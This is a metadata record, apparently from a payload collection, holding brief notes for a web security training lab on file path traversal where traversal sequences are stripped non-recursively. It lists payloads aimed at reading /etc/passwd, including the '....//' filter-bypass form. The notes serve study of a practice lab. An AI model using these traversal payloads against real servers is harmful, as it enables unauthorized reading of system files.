@@ -1,0 +1,29 @@
+id: wsa/directory-traversal/lab-03/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Directory Traversal
+tags:
+- wsa
+- directory-traversal
+source_repo: Web-Security-Academy-Series
+source_path: directory-traversal/lab-03/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/directory-traversal/lab-03/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 34d6bdde2b0cbf601fbad4417e3552934035f24685150681997f3f0a77b0ddda
+ingest_hash: 34d6bdde2b0cbf601fbad4417e3552934035f24685150681997f3f0a77b0ddda
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: |-
+  Lab #3 - File path traversal, traversal sequences stripped non-recursively
+
+  Target Goal - Retrieve the contents of the /etc/passwd file.
+
+  Analysis:
+
+  /etc/passwd
+  ../../../../etc/passwd
+  ....//....//....//....//etc/passwd
+
+  ../
